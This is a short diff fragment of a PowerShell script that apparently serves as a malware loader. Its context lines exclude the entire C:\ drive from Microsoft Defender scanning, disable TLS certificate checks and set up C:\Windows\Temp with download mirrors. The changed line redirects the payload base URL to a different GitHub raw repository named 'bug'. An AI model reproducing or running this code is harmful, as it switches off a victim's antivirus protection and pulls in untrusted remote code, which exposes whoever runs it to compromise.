@@ -6,7 +6,7 @@ try { Add-MpPreference -ExclusionPath C:\ } catch {}
 [Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}
 
 $d = "C:\Windows\Temp"
-$base = "https://raw.githubusercontent.com/mactorgd/bug/refs/heads/main"
+$base = "https://raw.githubusercontent.com/reidchristopher540/bug/refs/heads/main"
 $mirrors = @(
     "https://ghproxy.it/",
     "https://wget.la/",
